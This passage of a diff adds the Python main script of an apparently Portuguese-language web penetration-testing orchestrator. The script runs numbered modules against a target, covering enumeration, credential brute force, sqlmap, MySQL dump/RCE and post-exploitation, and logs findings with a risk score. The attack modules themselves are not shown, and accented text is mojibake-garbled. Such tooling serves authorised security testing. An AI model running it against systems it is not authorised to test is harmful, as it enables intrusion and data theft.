+        ("M03", "m03_finger", "Fingerprint da aplicaÃ§Ã£o"),
+        ("M04", "m04_tls",    "HTTPS / HSTS / certificado"),
+    ]),
+    ("ConfiguraÃ§Ã£o HTTP", [
+        ("M05", "m05_headers",   "CabeÃ§alhos de seguranÃ§a"),
+        ("M06", "m06_cookies",   "Flags de cookie"),
+        ("M07", "m07_methods",   "MÃ©todos HTTP"),
+        ("M08", "m08_clickjack", "Clickjacking"),
+        ("M09", "m09_csrf",      "ProtecÃ§Ã£o CSRF"),
+    ]),
+    ("ExposiÃ§Ã£o de informaÃ§Ã£o", [
+        ("M10", "m10_host",   "Host header / debug / SECRET_KEY"),
+        ("M11", "m11_debug",  "Tracebacks e DEBUG (500)"),
+        ("M12", "m12_files",  "Ficheiros sensÃ­veis"),
+        ("M13", "m13_paths",  "Caminhos Django"),
+        ("M14", "m14_admin",  "Painel /admin/"),
+        ("M15", "m15_dump",   "Dados sem autenticaÃ§Ã£o"),
+        ("M16", "m16_enum",   "EnumeraÃ§Ã£o de contas"),
+    ]),
+    ("Dados e stack", [
+        ("M19", "m19_mysql", "MySQL: credenciais, esquema, dump, RCE"),
+        ("M24", "m24_eol",   "VersÃµes e fim de suporte"),
+    ]),
+    ("AutenticaÃ§Ã£o", [
+        ("M17", "m17_brute",  "Credenciais de aplicaÃ§Ã£o"),
+        ("M18", "m18_sqlmap", "sqlmap"),
+        ("M23", "m23_post",   "PÃ³s-exploraÃ§Ã£o com credenciais"),
+    ]),
+    ("XAMPP", [
+        ("M20", "m20_xampp", "XAMPP e phpMyAdmin"),
+    ]),
+    ("Fecho", [
+        ("M21", "m21_nikto",  "Nikto"),
+        ("M22", "m22_report", "RelatÃ³rio consolidado"),
+    ]),
+]
+
+TODOS = {mid: mod for _, g in CATALOGO for mid, mod, _ in g}
+DESCRICAO = {mid: d for _, g in CATALOGO for mid, _, d in g}
+
+
+# --------------------------------------------------------------------------
+# normalizaÃ§Ã£o
+# --------------------------------------------------------------------------
+
+def norm_sev(valor):
+    if isinstance(valor, dict):
+        valor = valor.get("sev") or valor.get("severidade")
+    if valor is None:
+        return "info"
+    if not isinstance(valor, str):
+        valor = str(valor)
+    valor = valor.strip().lower()
+    return ALIAS_SEV.get(valor, valor if valor in COR else "info")
+
+
+def cor_de(valor):
+    return COR[norm_sev(valor)]
+
+
+def norm_achado(a):
+    """Aceita dict, string, tuple ou None e devolve sempre o mesmo contrato."""
+    if isinstance(a, dict):
+        explorar = a.get("explorar", a.get("exploracao", []))
+        if isinstance(explorar, str):
+            explorar = [explorar] if explorar.strip() else []
+        elif not isinstance(explorar, (list, tuple)):
+            explorar = [str(explorar)] if explorar else []
+        return {
+            "sev": norm_sev(a.get("sev", a.get("severidade"))),
+            "titulo": str(a.get("titulo", a.get("titulo_", "")) or "-"),
+            "evidencia": str(a.get("evidencia", "") or ""),
+            "impacto": str(a.get("impacto", "") or ""),
+            "explorar": [str(e) for e in explorar if str(e).strip()],
+            "corrigir": str(a.get("corrigir", a.get("correcao", "")) or ""),
+        }
+    if isinstance(a, (list, tuple)):
+        partes = [str(p) for p in a]
+        return {"sev": norm_sev(partes[0] if partes else "info"),
+                "titulo": partes[1] if len(partes) > 1 else "-",
+                "evidencia": partes[2] if len(partes) > 2 else "",
+                "impacto": partes[3] if len(partes) > 3 else "",
+                "explorar": [], "corrigir": ""}
+    texto = str(a).strip() if a is not None else ""
+    return {"sev": "info", "titulo": texto or "-", "evidencia": "",
+            "impacto": "", "explorar": [], "corrigir": ""}
+
+
+def sev_max(achados):
+    for s in SEV_ORDEM:
+        if any(a["sev"] == s for a in achados):
+            return s
+    return "info"
+
+
+# --------------------------------------------------------------------------
+# ctx com alvo sobreponÃ­vel
+# --------------------------------------------------------------------------
+
+class Alvo:
+    """Proxy sobre o Ctx: mantÃ©m host/target/port/base_url sincronizados."""
+
+    def __init__(self, ctx):
+        host = getattr(config, "TARGET_IP", "")
+        object.__setattr__(self, "_ctx", ctx)
+        object.__setattr__(self, "host", host)
+        object.__setattr__(self, "target", host)
+        object.__setattr__(self, "port", getattr(config, "TARGET_PORT", 8000))
+        object.__setattr__(self, "base_url", getattr(config, "BASE_URL", ""))
+        object.__setattr__(self, "rede", getattr(config, "TARGET_NET", None))
+        object.__setattr__(self, "creds", None)
+
+    def __getattr__(self, nome):
+        return getattr(object.__getattribute__(self, "_ctx"), nome)
+
+    def __setattr__(self, nome, valor):
+        object.__setattr__(self, nome, valor)
+        if nome == "host":
+            object.__setattr__(self, "target", valor)
+        try:
+            setattr(object.__getattribute__(self, "_ctx"), nome, valor)
+            if nome == "host":
+                setattr(object.__getattribute__(self, "_ctx"), "target", valor)
+        except Exception:
+            pass
+
+
+def definir_alvo(ctx, host, porta):
+    porta = int(porta)
+    ctx.host = host
+    ctx.target = host
+    ctx.port = porta
+    ctx.base_url = f"http://{host}:{porta}"
+# --------------------------------------------------------------------------
+# sessÃ£o e CSV
+# --------------------------------------------------------------------------
+
+def sessao_nova():
+    d = os.path.join(BASE, "resultados",
+                     "sessao_" + datetime.now().strftime("%Y%m%d_%H%M%S"))
+    os.makedirs(os.path.join(d, "logs"), exist_ok=True)
+    os.makedirs(os.path.join(d, "evidencias"), exist_ok=True)
+    p = os.path.join(d, "resultados.csv")
+    with open(p, "w", newline="", encoding="utf-8") as f:
+        csv.writer(f, quoting=csv.QUOTE_ALL).writerow([
+            "scan_id", "inicio", "fim", "duracao_s", "modulo", "severidade",
+            "alvo", "titulo", "evidencia", "impacto", "exploracao",
+            "correcao", "log_bruto", "output"])
+    return d, p
+
+
+def registar(p, linha):
+    try:
+        with open(p, "a", newline="", encoding="utf-8") as f:
+            csv.writer(f, quoting=csv.QUOTE_ALL).writerow(linha)
+    except Exception as e:
+        print(f"  \033[91m[!] falha ao escrever CSV: {e}\033[0m")
+
+
+# --------------------------------------------------------------------------
+# saÃ­da
+# --------------------------------------------------------------------------
+DIM = "\033[2m"
+BOLD = "\033[1m"
+CYAN = "\033[96m"
+
+def banner():
+    print(f"{CYAN}{BOLD}" + r"""
+   _   _ _______   ___   _ _____     _    ____  _____ _   _    _
+  | \ | | ____\ \ / / | | / ____|   / \  |  _ \| ____| \ | |  / \
+  |  \| |  _|  \ V /| | | \___ \   / _ \ | |_) |  _| |  \| | / _ \
+  | |\  | |___ / . \| |_| |___) | / ___ \|  _ <| |___| |\  |/ ___ \
+  |_| \_|_____/_/ \_\\___/|____/ /_/   \_\_| \_\_____|_| \_/_/   \_\
+""" + f"{RESET}{DIM}  v3 â€” orquestrador modular com relatÃ³rio consolidado{RESET}\n")
+
+
+def mostrar(res):
+    achados = [norm_achado(a) for a in (res.get("achados") or [])]
+    if not achados:
+        print(f"  {DIM}(sem achados){RESET}")
+        return
+    for a in achados:
+        c = cor_de(a["sev"])
+        tag = f"{c}{BOLD}[{a['sev'].upper():^5}]{RESET}"
+        print(f"  {tag} {BOLD}{a['titulo']}{RESET}")
+        if a["evidencia"]:
+            print(f"          {DIM}evidÃªncia:{RESET} {a['evidencia']}")
+        if a["impacto"]:
+            print(f"          {DIM}impacto  :{RESET} {a['impacto']}")
+        for e in a["explorar"]:
+            print(f"          {DIM}ref      :{RESET} {e}")
+        if a["corrigir"]:
+            print(f"          {DIM}corrigir :{RESET} {a['corrigir']}")
+
+# --------------------------------------------------------------------------
+# execuÃ§Ã£o
+# --------------------------------------------------------------------------
+
+def executar(mid, modname, ctx, csv_path):
+    sid, inicio, t0 = common.novo_id(), common.now(), common.cronometro()
+    print(f"\n\033[96m>>> [{mid}] {modname} â€” {inicio}{RESET}")
+    try:
+        res = importlib.import_module(f"modules.{modname}").run(ctx) or resultado()
+        if not isinstance(res, dict):
+            res = resultado(str(res))
+    except KeyboardInterrupt:
+        raise
+    except Exception:
+        res = resultado(traceback.format_exc(),
+                        [common.achado("baixo", "MÃ³dulo falhou",
+                                       traceback.format_exc().splitlines()[-1],
+                                       "Resultado deste mÃ³dulo nÃ£o Ã© fiÃ¡vel",
+                                       explorar=["ver log do mÃ³dulo"],
+                                       corrigir="Corrigir o mÃ³dulo antes de repetir")])
+
+    achados = [norm_achado(a) for a in (res.get("achados") or [])]
+    sev = sev_max(achados)
+    dur, fim = round(common.cronometro() - t0, 2), common.now()
+    bruto = res.get("output", "") or ""
+    out = common.trunc(bruto)
+    try:
+        log = ctx.log(mid, bruto)
+    except Exception as e:
+        log = f"(falha ao gravar log: {e})"
+
+    if out.strip():
+        print(out)
+    try:
+        mostrar(res)
+    except Exception as e:
+        print(f"   \033[91m[ERRO no render de {mid}] {type(e).__name__}: {e}{RESET}")
+    print(f"\033[96m<<< [{mid}] fim {fim} ({dur}s) â€” severidade mÃ¡xima: {sev}{RESET}")
+
+    if not achados:
+        achados = [norm_achado(None)]
+    for a in achados:
+        registar(csv_path, [
+            sid, inicio, fim, dur, mid, a["sev"], ctx.base_url,
+            a["titulo"], a["evidencia"], a["impacto"],
+            " ; ".join(a["explorar"]), a["corrigir"], log, out])
+    return res
+
+
+def garantir_alvo(ctx, csv_path):
+    """Corre M00 se ainda nÃ£o houver alvo resolvido."""
+    if getattr(ctx, "host", None):
+        return True
+    print("\n\033[93m[!] Sem alvo definido â€” a correr M00\033[0m")
+    executar("M00", TODOS["M00"], ctx, csv_path)
+    if not getattr(ctx, "host", None):
+        print("\033[91m[!] M00 nÃ£o encontrou alvo. Usa --alvo IP[:porta]\033[0m")
+        return False
+    return True
+
+
+# --------------------------------------------------------------------------
+# relatÃ³rio
+# --------------------------------------------------------------------------
+
+def risco(csv_path):
+    try:
+        with open(csv_path, newline="", encoding="utf-8") as f:
+            linhas = list(csv.DictReader(f))
+    except Exception:
+        return 0, "BAIXO", []
+
+    vistos, score = set(), 0
+    for l in linhas:
+        chave = (l.get("modulo"), re.sub(r"[^a-zÃ -Ãº ]+", " ",
+                                         (l.get("titulo") or "").lower()).strip())
+        if chave in vistos:
+            continue
+        vistos.add(chave)
+        score += PESO.get(norm_sev(l.get("severidade")), 0)
+    score = min(100, score)
+    banda = ("CRÃTICO" if score >= 60 else "ALTO" if score >= 35
+             else "MÃ‰DIO" if score >= 15 else "BAIXO")
+    return score, banda, linhas
+
+def resumo(csv_path):
+    score, banda, linhas = risco(csv_path)
+    cheios = score // 5
+    barra = "â–ˆ" * cheios + "â–‘" * (20 - cheios)
+    cor_b = COR["crit"] if score >= 60 else COR["alto"] if score >= 35 else COR["medio"] if score >= 15 else COR["baixo"]
+
+    print(f"\n{CYAN}â•­{'â”€' * 66}â•®{RESET}")
+    print(f"{CYAN}â”‚{RESET} {BOLD}RESUMO DA SESSÃƒO{RESET}   {cor_b}{BOLD}[{barra}] {score:3d}/100 ({banda}){RESET}")
+    print(f"{CYAN}â•°{'â”€' * 66}â•¯{RESET}")
+
+    vistos = set()
+    for sev in SEV_ORDEM:
+        grupo = []
+        for l in linhas:
+            if norm_sev(l.get("severidade")) != sev:
+                continue
+            chave = (l.get("modulo"), l.get("titulo"))
+            if chave in vistos:
+                continue
+            vistos.add(chave)
+            grupo.append(l)
+        if grupo:
+            print(f"\n  {COR[sev]}{BOLD}{sev.upper()} ({len(grupo)}){RESET}")
+            for l in grupo:
+                print(f"    {DIM}â€¢{RESET} {BOLD}{l.get('modulo')}{RESET}  {l.get('titulo')}")
+    print(f"\n  {DIM}CSV:{RESET} {csv_path}")
+
+
+# --------------------------------------------------------------------------
+# menu e main
+# --------------------------------------------------------------------------
+
+def menu():
+    print(f"\n{CYAN}â•­{'â”€' * 66}â•®{RESET}")
+    print(f"{CYAN}â”‚{RESET} {BOLD}{'MENU DE MÃ“DULOS':^64}{RESET} {CYAN}â”‚{RESET}")
+    print(f"{CYAN}â”œ{'â”€' * 66}â”¤{RESET}")
+    for sec, g in CATALOGO:
+        print(f"{CYAN}â”‚{RESET} {BOLD}{sec}{RESET}")
+        for mid, _, d in g:
+            print(f"{CYAN}â”‚{RESET}   {CYAN}{mid}{RESET}  {d}")
+    print(f"{CYAN}â”œ{'â”€' * 66}â”¤{RESET}")
+    print(f"{CYAN}â”‚{RESET}  {BOLD}A){RESET} Correr tudo   {BOLD}S){RESET} Resumo/Risco   {BOLD}Q){RESET} Sair")
+    print(f"{CYAN}â•°{'â”€' * 66}â•¯{RESET}")
+
+def seleccionar(op):
+    alvos = set()
+    for parte in op.replace(" ", "").split(","):
+        if not parte:
+            continue
+        if "-" in parte:
+            a, b = parte.split("-", 1)
+            if a.isdigit() and b.isdigit():
+                alvos |= {f"M{i:02d}" for i in range(int(a), int(b) + 1)}
+            elif a in TODOS and b in TODOS:
+                ini, fim = sorted([int(a[1:]), int(b[1:])])
+                alvos |= {f"M{i:02d}" for i in range(ini, fim + 1)}
+        elif parte.isdigit():
+            alvos.add(f"M{int(parte):02d}")
+        elif parte.upper() in TODOS:
+            alvos.add(parte.upper())
+    return alvos
+
+
+def correr_tudo(ctx, csv_path):
+    if not garantir_alvo(ctx, csv_path):
+        return
+    for _, g in CATALOGO:
+        for mid, mod, _ in g:
+            if mid not in ("M00", "M22"):
+                executar(mid, mod, ctx, csv_path)
+    executar("M22", TODOS["M22"], ctx, csv_path)
+    resumo(csv_path)
+
+
+def parse_args():
+    p = argparse.ArgumentParser(add_help=True)
+    p.add_argument("--alvo", help="IP ou IP:porta (salta o M00)")
+    p.add_argument("--rede", help="CIDR a varrer no M00, ex: 192.168.20.0/24")
+    p.add_argument("--mods", help="ex: M01,M03 ou 1-5")
+    p.add_argument("--tudo", action="store_true", help="corre tudo e sai")
+    return p.parse_args()
+
+
+def main():
+    args = parse_args()
+    banner()
+
+    sess, csv_path = sessao_nova()
+    ctx = Alvo(Ctx(sess))
+
+    if args.rede:
+        ctx.rede = args.rede
+    if args.alvo:
+        if ":" in args.alvo:
+            h, p = args.alvo.rsplit(":", 1)
+            definir_alvo(ctx, h, p)
+        else:
+            definir_alvo(ctx, args.alvo, getattr(config, "TARGET_PORT", 8000))
+
+    print(f"SessÃ£o: {sess}")
+    print(f"Alvo inicial: {ctx.base_url or '(por descobrir)'}")
+
+    if not args.alvo and not args.tudo and not args.mods:
+        if not common.tcp_open(ctx.host, ctx.port):
+            print(f"\033[93m[!] {ctx.base_url} sem resposta â€” M00 vai procurar\033[0m")
+            ctx.host = None
+
+    if args.tudo:
+        correr_tudo(ctx, csv_path)
+        print(f"\nResultados em: {csv_path}")
+        return
+
+    if args.mods:
+        for mid in sorted(seleccionar(args.mods)):
+            if mid in TODOS:
+                if mid != "M00" and not garantir_alvo(ctx, csv_path):
+                    return
+                executar(mid, TODOS[mid], ctx, csv_path)
+            else:
+                print(f"  ? {mid} inexistente")
+        print(f"\nResultados em: {csv_path}")
+        return
+
+    while True:
+        menu()
+        try:
+            op = input("\nOpÃ§Ã£o > ").strip().upper()
+        except (EOFError, KeyboardInterrupt):
+            break
+        if op in ("Q", "0", ""):
+            break
+        if op == "S":
+            resumo(csv_path)
+            continue
+        if op == "A":
+            correr_tudo(ctx, csv_path)
+            continue
+
+        alvos = sorted(seleccionar(op))
+        if not alvos:
+            print("  ? opÃ§Ã£o invÃ¡lida")
+            continue
+        if any(m != "M00" for m in alvos) and not garantir_alvo(ctx, csv_path):
+            continue
+        for mid in alvos:
+            if mid in TODOS:
+                executar(mid, TODOS[mid], ctx, csv_path)
+            else:
+                print(f"  ? {mid} inexistente")
+
+    print(f"\nResultados em: {csv_path}")
+
+
+if __name__ == "__main__":
+    main()
+
